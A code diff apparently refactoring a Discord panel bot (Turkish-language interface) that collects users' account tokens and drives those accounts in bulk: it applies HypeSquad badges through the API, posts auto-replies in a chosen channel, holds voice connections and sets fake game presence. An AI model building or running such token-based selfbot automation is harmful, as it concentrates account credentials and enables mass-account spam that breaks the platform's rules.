-          if (selectedValue === 'all_accounts') {
-            let stoppedCount = 0;
-            for (const tObj of tokens) {
-              if (disconnectSelfBot(tObj.token)) stoppedCount++;
-            }
-            return interaction.update({ content: `❌ **${stoppedCount}** hesabın ses bağlantısı durduruldu.`, components: [] });
-          }
-          const targetAccount = tokens[parseInt(selectedValue, 10)];
-          if (!targetAccount) {
-            return interaction.update({ content: '❌ Seçilen hesap bulunamadı.', components: [] });
-          }
-          disconnectSelfBot(targetAccount.token);
-          return interaction.update({ content: `❌ **${targetAccount.name} (${targetAccount.username})** hesabının ses bağlantısı durduruldu.`, components: [] });
-        }
-      }
-
-      // --- 3. HYPESQUAD BOTU ---
-      if (p === 'hypesquad') {
-        if (interaction.isButton() && cid === `${p}_add_hs`) {
-          const tokens = userTokens.get(userId);
-          if (!tokens || tokens.length === 0) {
-            return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_account`)
-            .setPlaceholder('Rozet eklenecek hesabı seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplara rozet verilecek' },
-              ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
-            ]);
-          return interaction.reply({ content: 'HypeSquad rozeti eklemek istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
-          const houseMenu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_house_${interaction.values[0]}`)
-            .setPlaceholder('HypeSquad Evi (Rozet) seçin...')
-            .addOptions([
-              { label: 'Bravery (Mor)', value: '1', description: 'Bravery rozetini tanımlar', emoji: '🟣' },
-              { label: 'Brilliance (Kırmızı/Turuncu)', value: '2', description: 'Brilliance rozetini tanımlar', emoji: '🔴' },
-              { label: 'Balance (Yeşil/Camgöbeği)', value: '3', description: 'Balance rozetini tanımlar', emoji: '🟢' }
-            ]);
-          return interaction.update({ content: 'Hesap için tanımlamak istediğiniz HypeSquad rozetini seçin:', components: [new ActionRowBuilder().addComponents(houseMenu)] });
-        }
-
-        if (interaction.isStringSelectMenu() && cid.startsWith(`${p}_select_house_`)) {
-          const accountSelection = cid.replace(`${p}_select_house_`, '');
-          const houseId = parseInt(interaction.values[0], 10);
-          const houseNames = { 1: 'Bravery', 2: 'Brilliance', 3: 'Balance' };
-          const selectedHouseName = houseNames[houseId];
-
-          const tokens = userTokens.get(userId) || [];
-          const targetTokens = accountSelection === 'all_accounts' ? tokens : [tokens[parseInt(accountSelection, 10)]].filter(Boolean);
-
-          await interaction.update({ content: `⏳ Seçilen ${targetTokens.length} hesap için HypeSquad rozeti uygulanıyor...`, components: [] });
-          let successCount = 0;
-          let failCount = 0;
-
-          for (const tObj of targetTokens) {
-            try {
-              const response = await fetch('https://discord.com/api/v9/hypesquad/online', {
-                method: 'POST',
-                headers: { Authorization: tObj.token, 'Content-Type': 'application/json' },
-                body: JSON.stringify({ house_id: houseId })
-              });
-              if (response.status === 204) successCount++;
-              else failCount++;
-            } catch {
-              failCount++;
-            }
-          }
-
-          return interaction.editReply({
-            content: `🛡️ **HypeSquad İşlemi Tamamlandı!**\n✨ Seçilen Ev: **${selectedHouseName}**\n✅ Başarılı: **${successCount}** hesap\n❌ Hata alınan: **${failCount}** hesap`
-          });
-        }
-      }
-
-      // --- 4. AUTO-REPLY BOTU ---
-      if (p === 'reply') {
-        if (interaction.isButton() && cid === `${p}_start_action`) {
-          const tokens = userTokens.get(userId);
-          if (!tokens || tokens.length === 0) {
-            return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_account`)
-            .setPlaceholder('Hesap seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplar otomatik reply atar' },
-              ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
-            ]);
-          return interaction.reply({ content: 'Otomatik reply yapacak hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
-          const modal = new ModalBuilder().setCustomId(`${p}_modal_${interaction.values[0]}`).setTitle('Otomatik Reply Ayarları');
-          modal.addComponents(
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('channel_id').setLabel('Kanal ID-si').setStyle(TextInputStyle.Short).setRequired(true)),
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('trigger_text').setLabel('Hangi mesaj gelince yazsın? (örn: sa)').setPlaceholder('SA, Sa, sA, sa hepsi eşleşir').setStyle(TextInputStyle.Short).setRequired(true)),
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('reply_messages').setLabel('Hangi mesaj atılsın? (Her Enter = ayrı reply)').setPlaceholder('as\nhg').setStyle(TextInputStyle.Paragraph).setRequired(true))
-          );
-          return interaction.showModal(modal);
-        }
-
-        if (interaction.isModalSubmit() && cid.startsWith(`${p}_modal_`)) {
-          const selectedValue = cid.replace(`${p}_modal_`, '');
-          const channelId = interaction.fields.getTextInputValue('channel_id').trim();
-          const triggerRaw = interaction.fields.getTextInputValue('trigger_text').trim().toLowerCase();
-          const replyLines = interaction.fields.getTextInputValue('reply_messages').split(/\r?\n/).map(l => l.trim()).filter(l => l.length > 0);
-
-          if (!triggerRaw) return interaction.reply({ content: '❌ Tetikleyici mesaj boş olamaz!', ephemeral: true });
-          if (replyLines.length === 0) return interaction.reply({ content: '❌ En az 1 cevap mesajı girmelisiniz!', ephemeral: true });
-
-          const tokens = userTokens.get(userId) || [];
-          const targetTokens = selectedValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedValue, 10)]].filter(Boolean);
-
-          if (!activeAutoReplies.has(userId)) activeAutoReplies.set(userId, []);
-          for (const tObj of targetTokens) {
-            const listener = new UserGatewayListener(tObj.token, `${tObj.name} (${tObj.username})`, async (msgData, selfUserId) => {
-              if (!msgData || !msgData.id || !msgData.channel_id) return;
-              if (msgData.channel_id !== channelId) return;
-              if (msgData.author?.bot) return;
-              if (selfUserId && msgData.author?.id === selfUserId) return;
-              if ((msgData.content || '').trim().toLowerCase() === triggerRaw) {
-                await sendRepliesSequentially(tObj.token, channelId, msgData.id, replyLines);
-              }
-            });
-            listener.connect();
-            activeAutoReplies.get(userId).push({ listener, token: tObj.token, name: tObj.name, username: tObj.username, channelId });
-          }
-
-          return interaction.reply({
-            content: `▶️ **Otomatik Reply Başlatıldı!**\n👤 **Hesap Sayısı:** ${targetTokens.length}\n📌 **Kanal ID:** \`${channelId}\`\n🎯 **Tetikleyici:** \`${triggerRaw}\`\n💬 **Sıra:** ${replyLines.map(l => `\`${l}\``).join(' ➔ ')}`,
-            ephemeral: true
-          });
-        }
-
-        if (interaction.isButton() && cid === `${p}_stop_all`) {
-          const userSessions = activeAutoReplies.get(userId);
-          if (!userSessions || userSessions.length === 0) {
-            return interaction.reply({ content: 'ℹ️ Aktif otomatik reply süreciniz bulunmuyor.', ephemeral: true });
-          }
-          const uniqueAccounts = [];
-          const seenTokens = new Set();
-          for (const sp of userSessions) {
-            if (!seenTokens.has(sp.token)) {
-              seenTokens.add(sp.token);
-              uniqueAccounts.push(sp);
-            }
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_stop_account`)
-            .setPlaceholder('Durdurmak istediğiniz hesabı seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Bütün hesaplardaki aktif dinlemeleri durdurur', emoji: '❌' },
-              ...uniqueAccounts.map((sp) => ({
-                label: `${sp.name} (${sp.username})`.slice(0, 100),
-                value: sp.token,
-                description: `Bu hesabı durdur (Kanal: ${sp.channelId})`.slice(0, 100),
-                emoji: '❌'
-              }))
-            ]);
-          return interaction.reply({ content: 'Durdurmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_stop_account`) {
-          const selectedValue = interaction.values[0];
-          const userSessions = activeAutoReplies.get(userId) || [];
-          if (selectedValue === 'all_accounts') {
-            for (const item of userSessions) item.listener.destroy();
-            activeAutoReplies.set(userId, []);
-            return interaction.reply({ content: '🛑 Hesaplarınızdaki bütün aktif otomatik reply süreçleri durduruldu.', ephemeral: true });
-          }
-          const remaining = [];
-          let stoppedCount = 0;
-          let stoppedAccountName = '';
-          for (const item of userSessions) {
-            if (item.token === selectedValue) {
-              item.listener.destroy();
-              stoppedCount++;
-              stoppedAccountName = `${item.name} (${item.username})`;
-            } else {
-              remaining.push(item);
-            }
-          }
-          activeAutoReplies.set(userId, remaining);
-          return interaction.reply({
-            content: stoppedCount > 0 ? `⏹️ **${stoppedAccountName}** hesabındaki otomatik reply durduruldu.` : 'ℹ️ Bu hesap için aktif süreç bulunamadı.',
-            ephemeral: true
-          });
-        }
-      }
-
-      // --- 5. CUSTOM RPC BOTU (AYRI) ---
-      if (p === 'custom_rpc') {
-        if (interaction.isButton() && cid === `${p}_start_action`) {
-          const tokens = userTokens.get(userId);
-          if (!tokens || tokens.length === 0) {
-            return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_account`)
-            .setPlaceholder('RPC uygulanacak hesabı seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplara özel RPC uygular' },
-              ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
-            ]);
-          return interaction.reply({ content: 'Özel RPC başlatmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
-          const modal = new ModalBuilder().setCustomId(`${p}_modal_${interaction.values[0]}`).setTitle('Custom RPC Ayarları');
-          modal.addComponents(
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('rpc_name').setLabel('Aktivite / Oyun Adı').setStyle(TextInputStyle.Short).setRequired(true)),
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('rpc_details').setLabel('Detay (Details - isteğe bağlı)').setStyle(TextInputStyle.Short).setRequired(false)),
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('rpc_state').setLabel('Durum (State - isteğe bağlı)').setStyle(TextInputStyle.Short).setRequired(false))
-          );
-          return interaction.showModal(modal);
-        }
-
-        if (interaction.isModalSubmit() && cid.startsWith(`${p}_modal_`)) {
-          const selectedValue = cid.replace(`${p}_modal_`, '');
-          const rpcName = interaction.fields.getTextInputValue('rpc_name').trim();
-          const rpcDetails = interaction.fields.getTextInputValue('rpc_details').trim();
-          const rpcState = interaction.fields.getTextInputValue('rpc_state').trim();
-
-          const tokens = userTokens.get(userId) || [];
-          const targetTokens = selectedValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedValue, 10)]].filter(Boolean);
-          await interaction.deferReply({ ephemeral: true });
-
-          if (!activeRPCs.has(userId)) activeRPCs.set(userId, []);
-          let startedCount = 0;
-          for (const tObj of targetTokens) {
-            const session = await startGatewayRPC(tObj.token, tObj.name, {
-              name: rpcName,
-              type: 0,
-              details: rpcDetails || undefined,
-              state: rpcState || undefined,
-              timestamps: { start: Date.now() }
-            });
-            if (session && typeof session.stop === 'function') {
-              activeRPCs.get(userId).push({ token: tObj.token, name: tObj.name, username: tObj.username, stop: session.stop });
-              startedCount++;
-            }
-          }
-          return interaction.editReply({ content: `🚀 Seçilen ${startedCount} hesap için Custom RPC başlatıldı: **${rpcName}**` });
-        }
-      }
-
-      // --- 6. READY RPC BOTU (AYRI) ---
-      if (p === 'ready_rpc') {
-        if (interaction.isButton() && cid === `${p}_start_action`) {
-          const tokens = userTokens.get(userId);
-          if (!tokens || tokens.length === 0) {
-            return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_account`)
-            .setPlaceholder('RPC uygulanacak hesabı seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplara hazır oyun RPC uygular' },
-              ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
-            ]);
-          return interaction.reply({ content: 'Hazır oyun RPC başlatmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
-          const selectedAccountValue = interaction.values[0];
-          const games = cachedGames.length > 0 ? cachedGames : READY_GAMES;
-          const listToShow = games.slice(0, 25);
-          gameChoiceCache.set(userId, listToShow);
-
-          const gameMenu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_pick_game_${selectedAccountValue}`)
-            .setPlaceholder('Hazır oyun listesinden seçin...')
-            .addOptions(
-              listToShow.map((game, idx) => ({
-                label: game.name.slice(0, 100),
-                value: String(idx),
-                description: `Hazır Oyun (${game.id})`.slice(0, 100),
-                emoji: '🎮'
-              }))
-            );
-
-          const searchBtn = new ButtonBuilder()
-            .setCustomId(`${p}_open_search_${selectedAccountValue}`)
-            .setLabel('Oyun Ara')
-            .setStyle(ButtonStyle.Secondary)
-            .setEmoji('🔎');
-
-          return interaction.update({
-            content: `🎮 **${games.length}** hazır oyun mevcut. Listeden seçin veya **Oyun Ara** ile arayın:`,
-            components: [
-              new ActionRowBuilder().addComponents(gameMenu),
-              new ActionRowBuilder().addComponents(searchBtn)
-            ]
-          });
-        }
-
-        if (interaction.isButton() && cid.startsWith(`${p}_open_search_`)) {
-          const selectedAccountValue = cid.replace(`${p}_open_search_`, '');
-          const modal = new ModalBuilder().setCustomId(`${p}_search_modal_${selectedAccountValue}`).setTitle('Hazır Oyun Ara');
-          modal.addComponents(
-            new ActionRowBuilder().addComponents(
-              new TextInputBuilder()
-                .setCustomId('ready_game_filter')
-                .setLabel('Oyun adı')
-                .setPlaceholder('Örn: Minecraft, Valorant, GTA...')
-                .setStyle(TextInputStyle.Short)
-                .setRequired(true)
-            )
-          );
-          return interaction.showModal(modal);
-        }
-
-        if (interaction.isModalSubmit() && cid.startsWith(`${p}_search_modal_`)) {
-          const selectedAccountValue = cid.replace(`${p}_search_modal_`, '');
-          const filterText = interaction.fields.getTextInputValue('ready_game_filter').trim().toLowerCase();
-          await interaction.deferReply({ ephemeral: true });
-
-          const games = cachedGames.length > 0 ? cachedGames : await getReadyGames();
-          const matchedGames = games.filter(g => g.name.toLowerCase().includes(filterText));
-          const listToShow = matchedGames.slice(0, 25);
-
-          if (listToShow.length === 0) {
-            return interaction.editReply({ content: `❌ **"${filterText}"** ile eşleşen hazır oyun bulunamadı.` });
-          }
-
-          gameChoiceCache.set(userId, listToShow);
-          const gameMenu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_pick_game_${selectedAccountValue}`)
-            .setPlaceholder('Hazır oyun listesinden seçin...')
-            .addOptions(
-              listToShow.map((game, idx) => ({
-                label: game.name.slice(0, 100),
-                value: String(idx),
-                description: `Hazır Oyun (${game.id})`.slice(0, 100),
-                emoji: '🎮'
-              }))
-            );
-
-          return interaction.editReply({
-            content: `🔎 **${matchedGames.length}** hazır oyun bulundu. RPC yapmak istediğiniz hazır oyunu seçin:`,
-            components: [new ActionRowBuilder().addComponents(gameMenu)]
-          });
-        }
-
-        if (interaction.isStringSelectMenu() && cid.startsWith(`${p}_pick_game_`)) {
-          const selectedAccountValue = cid.replace(`${p}_pick_game_`, '');
-          const gameIdx = parseInt(interaction.values[0], 10);
-          const choices = gameChoiceCache.get(userId) || [];
-          const selectedGame = choices[gameIdx];
-
-          if (!selectedGame) {
-            return interaction.update({
-              content: '⚠️ Oyun seçimi zaman aşımına uğradı. Lütfen **Başlat** butonuna tekrar basın.',
-              components: []
-            });
-          }
-
-          const tokens = userTokens.get(userId) || [];
-          const targetTokens = selectedAccountValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedAccountValue, 10)]].filter(Boolean);
-          await interaction.update({
-            content: `⏳ **${selectedGame.name}** hazır oyun RPC başlatılıyor...`,
-            components: []
-          });
-
-          if (!activeRPCs.has(userId)) activeRPCs.set(userId, []);
-          let startedCount = 0;
-          for (const tObj of targetTokens) {
-            const session = await startGatewayRPC(tObj.token, tObj.name, {
-              name: selectedGame.name,
-              application_id: selectedGame.id,
-              type: 0,
-              timestamps: { start: Date.now() }
-            });
-            if (session && typeof session.stop === 'function') {
-              activeRPCs.get(userId).push({ token: tObj.token, name: tObj.name, username: tObj.username, stop: session.stop });
-              startedCount++;
-            }
-          }
-
-          return interaction.editReply({
-            content: `🚀 Seçilen **${startedCount}** hesap için hazır oyun RPC başlatıldı: **${selectedGame.name}**`
-          });
-        }
-      }
-
-      // --- ORTAQ RPC DURDURMA (custom_rpc VƏ ready_rpc ÜÇÜN) ---
-      if (p === 'custom_rpc' || p === 'ready_rpc') {
-        if (interaction.isButton() && cid === `${p}_stop_all`) {
-          const userRPCs = activeRPCs.get(userId) || [];
-          if (userRPCs.length === 0) {
-            return interaction.reply({ content: 'ℹ️ Aktif RPC süreciniz bulunmuyor.', ephemeral: true });
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_stop_rpc_account`)
-            .setPlaceholder('RPC durdurulacak hesabı seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Aktif olan bütün hesapların RPC-sini durdurur', emoji: '❌' },
-              ...userRPCs.map((r, index) => ({
-                label: `${r.name} (${r.username})`.slice(0, 100),
-                value: index.toString(),
-                description: 'Bu hesabın RPC-sini durdur',
-                emoji: '❌'
-              }))
-            ]);
-          return interaction.reply({ content: 'RPC durdurmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_stop_rpc_account`) {
-          const selectedValue = interaction.values[0];
-          const userRPCs = activeRPCs.get(userId) || [];
-          if (selectedValue === 'all_accounts') {
-            for (const rpcItem of userRPCs) {
-              if (rpcItem && typeof rpcItem.stop === 'function') rpcItem.stop();
-            }
-            activeRPCs.set(userId, []);
-            return interaction.update({ content: '🛑 Hesaplarınızdaki bütün aktif RPC süreçleri durduruldu.', components: [] });
-          }
-          const index = parseInt(selectedValue, 10);
-          const removedRPC = userRPCs.splice(index, 1)[0];
-          if (removedRPC && typeof removedRPC.stop === 'function') removedRPC.stop();
-          activeRPCs.set(userId, userRPCs);
-          return interaction.update({
-            content: `🛑 **${removedRPC ? `${removedRPC.name} (${removedRPC.username})` : 'Seçilen hesap'}** için aktif RPC durduruldu.`,
-            components: []
-          });
-        }
-      }
-    } catch (err) {
-      console.error(`[${config.title}] Interaction hatası:`, err);
-      if (!interaction.replied && !interaction.deferred) {
-        await interaction.reply({ content: '❌ İşlem sırasında bir hata oluştu.', ephemeral: true }).catch(() => {});
+        activeAutoReplies.set(userId, remaining);
+        return interaction.reply({
+          content: stoppedCount > 0 ? `⏹️ **${stoppedAccountName}** hesabındaki otomatik reply durduruldu.` : 'ℹ️ Bu hesap için aktif süreç bulunamadı.',
+          ephemeral: true
+        });
       }
     }
-  });
 
-  client.login(token).catch(err => {
-    console.error(`❌ [${config.title}] Giriş hatası (${config.envName}):`, err.message);
-  });
+    // --- 5. CUSTOM RPC BOTU ---
+    if (p === 'custom_rpc') {
+      const activeRPCs = state.activeRPCs;
 
-  return client;
-}
+      if (interaction.isButton() && cid === `${p}_start_action`) {
+        const tokens = userTokens.get(userId);
+        if (!tokens || tokens.length === 0) {
+          return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
+        }
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_account`)
+          .setPlaceholder('RPC uygulanacak hesabı seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplara özel RPC uygular' },
+            ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
+          ]);
+        return interaction.reply({ content: 'Özel RPC başlatmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
 
-// --- BÜTÜN BOTLARI BAŞLAT ---
-let startedBots = 0;
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
+        const modal = new ModalBuilder().setCustomId(`${p}_modal_${interaction.values[0]}`).setTitle('Custom RPC Ayarları');
+        modal.addComponents(
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('rpc_name').setLabel('Aktivite / Oyun Adı').setStyle(TextInputStyle.Short).setRequired(true)),
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('rpc_details').setLabel('Detay (Details - isteğe bağlı)').setStyle(TextInputStyle.Short).setRequired(false)),
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('rpc_state').setLabel('Durum (State - isteğe bağlı)').setStyle(TextInputStyle.Short).setRequired(false))
+        );
+        return interaction.showModal(modal);
+      }
 
-for (const cfg of BOT_CONFIGS) {
-  const token = process.env[cfg.envName];
-  if (!token) {
-    console.warn(`⚠️ ${cfg.envName} tapılmadı — ${cfg.title} (${cfg.panelCommand}) atlandı.`);
-    continue;
+      if (interaction.isModalSubmit() && cid.startsWith(`${p}_modal_`)) {
+        const selectedValue = cid.replace(`${p}_modal_`, '');
+        const rpcName = interaction.fields.getTextInputValue('rpc_name').trim();
+        const rpcDetails = interaction.fields.getTextInputValue('rpc_details').trim();
+        const rpcState = interaction.fields.getTextInputValue('rpc_state').trim();
+
+        const tokens = userTokens.get(userId) || [];
+        const targetTokens = selectedValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedValue, 10)]].filter(Boolean);
+        await interaction.deferReply({ ephemeral: true });
+
+        if (!activeRPCs.has(userId)) activeRPCs.set(userId, []);
+        let startedCount = 0;
+        for (const tObj of targetTokens) {
+          const session = await startGatewayRPC(tObj.token, tObj.name, {
+            name: rpcName,
+            type: 0,
+            details: rpcDetails || undefined,
+            state: rpcState || undefined,
+            timestamps: { start: Date.now() }
+          });
+          if (session && typeof session.stop === 'function') {
+            activeRPCs.get(userId).push({ token: tObj.token, name: tObj.name, username: tObj.username, stop: session.stop });
+            startedCount++;
+          }
+        }
+        return interaction.editReply({ content: `🚀 Seçilen ${startedCount} hesap için Custom RPC başlatıldı: **${rpcName}**` });
+      }
+    }
+
+    // --- 6. READY RPC BOTU ---
+    if (p === 'ready_rpc') {
+      const activeRPCs = state.activeRPCs;
+      const gameChoiceCache = state.gameChoiceCache;
+
+      if (interaction.isButton() && cid === `${p}_start_action`) {
+        const tokens = userTokens.get(userId);
+        if (!tokens || tokens.length === 0) {
+          return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
+        }
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_account`)
+          .setPlaceholder('RPC uygulanacak hesabı seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplara hazır oyun RPC uygular' },
+            ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
+          ]);
+        return interaction.reply({ content: 'Hazır oyun RPC başlatmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
+
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
+        const selectedAccountValue = interaction.values[0];
+        const games = cachedGames.length > 0 ? cachedGames : READY_GAMES;
+        const listToShow = games.slice(0, 25);
+        gameChoiceCache.set(userId, listToShow);
+
+        const gameMenu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_pick_game_${selectedAccountValue}`)
+          .setPlaceholder('Hazır oyun listesinden seçin...')
+          .addOptions(
+            listToShow.map((game, idx) => ({
+              label: game.name.slice(0, 100),
+              value: String(idx),
+              description: `Hazır Oyun (${game.id})`.slice(0, 100),
+              emoji: '🎮'
+            }))
+          );
+
+        const searchBtn = new ButtonBuilder()
+          .setCustomId(`${p}_open_search_${selectedAccountValue}`)
+          .setLabel('Oyun Ara')
+          .setStyle(ButtonStyle.Secondary)
+          .setEmoji('🔎');
+
+        return interaction.update({
+          content: `🎮 **${games.length}** hazır oyun mevcut. Listeden seçin veya **Oyun Ara** ile arayın:`,
+          components: [
+            new ActionRowBuilder().addComponents(gameMenu),
+            new ActionRowBuilder().addComponents(searchBtn)
+          ]
+        });
+      }
+
+      if (interaction.isButton() && cid.startsWith(`${p}_open_search_`)) {
+        const selectedAccountValue = cid.replace(`${p}_open_search_`, '');
+        const modal = new ModalBuilder().setCustomId(`${p}_search_modal_${selectedAccountValue}`).setTitle('Hazır Oyun Ara');
+        modal.addComponents(
+          new ActionRowBuilder().addComponents(
+            new TextInputBuilder()
+              .setCustomId('ready_game_filter')
+              .setLabel('Oyun adı')
+              .setPlaceholder('Örn: Minecraft, Valorant, GTA...')
+              .setStyle(TextInputStyle.Short)
+              .setRequired(true)
+          )
+        );
+        return interaction.showModal(modal);
+      }
+
+      if (interaction.isModalSubmit() && cid.startsWith(`${p}_search_modal_`)) {
+        const selectedAccountValue = cid.replace(`${p}_search_modal_`, '');
+        const filterText = interaction.fields.getTextInputValue('ready_game_filter').trim().toLowerCase();
+        await interaction.deferReply({ ephemeral: true });
+
+        const games = cachedGames.length > 0 ? cachedGames : await getReadyGames();
+        const matchedGames = games.filter(g => g.name.toLowerCase().includes(filterText));
+        const listToShow = matchedGames.slice(0, 25);
+
+        if (listToShow.length === 0) {
+          return interaction.editReply({ content: `❌ **"${filterText}"** ile eşleşen hazır oyun bulunamadı.` });
+        }
+
+        gameChoiceCache.set(userId, listToShow);
+        const gameMenu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_pick_game_${selectedAccountValue}`)
+          .setPlaceholder('Hazır oyun listesinden seçin...')
+          .addOptions(
+            listToShow.map((game, idx) => ({
+              label: game.name.slice(0, 100),
+              value: String(idx),
+              description: `Hazır Oyun (${game.id})`.slice(0, 100),
+              emoji: '🎮'
+            }))
+          );
+
+        return interaction.editReply({
+          content: `🔎 **${matchedGames.length}** hazır oyun bulundu. RPC yapmak istediğiniz hazır oyunu seçin:`,
+          components: [new ActionRowBuilder().addComponents(gameMenu)]
+        });
+      }
+
+      if (interaction.isStringSelectMenu() && cid.startsWith(`${p}_pick_game_`)) {
+        const selectedAccountValue = cid.replace(`${p}_pick_game_`, '');
+        const gameIdx = parseInt(interaction.values[0], 10);
+        const choices = gameChoiceCache.get(userId) || [];
+        const selectedGame = choices[gameIdx];
+
+        if (!selectedGame) {
+          return interaction.update({
+            content: '⚠️ Oyun seçimi zaman aşımına uğradı. Lütfen **Başlat** butonuna tekrar basın.',
+            components: []
+          });
+        }
+
+        const tokens = userTokens.get(userId) || [];
+        const targetTokens = selectedAccountValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedAccountValue, 10)]].filter(Boolean);
+        await interaction.update({
+          content: `⏳ **${selectedGame.name}** hazır oyun RPC başlatılıyor...`,
+          components: []
+        });
+
+        if (!activeRPCs.has(userId)) activeRPCs.set(userId, []);
+        let startedCount = 0;
+        for (const tObj of targetTokens) {
+          const session = await startGatewayRPC(tObj.token, tObj.name, {
+            name: selectedGame.name,
+            application_id: selectedGame.id,
+            type: 0,
+            timestamps: { start: Date.now() }
+          });
+          if (session && typeof session.stop === 'function') {
+            activeRPCs.get(userId).push({ token: tObj.token, name: tObj.name, username: tObj.username, stop: session.stop });
+            startedCount++;
+          }
+        }
+
+        return interaction.editReply({
+          content: `🚀 Seçilen **${startedCount}** hesap için hazır oyun RPC başlatıldı: **${selectedGame.name}**`
+        });
+      }
+    }
+
+    // --- ORTAQ RPC DURDURMA (custom_rpc VƏ ready_rpc ÜÇÜN) ---
+    if (p === 'custom_rpc' || p === 'ready_rpc') {
+      const activeRPCs = state.activeRPCs;
+
+      if (interaction.isButton() && cid === `${p}_stop_all`) {
+        const userRPCs = activeRPCs.get(userId) || [];
+        if (userRPCs.length === 0) {
+          return interaction.reply({ content: 'ℹ️ Aktif RPC süreciniz bulunmuyor.', ephemeral: true });
+        }
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_stop_rpc_account`)
+          .setPlaceholder('RPC durdurulacak hesabı seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Aktif olan bütün hesapların RPC-sini durdurur', emoji: '❌' },
+            ...userRPCs.map((r, index) => ({
+              label: `${r.name} (${r.username})`.slice(0, 100),
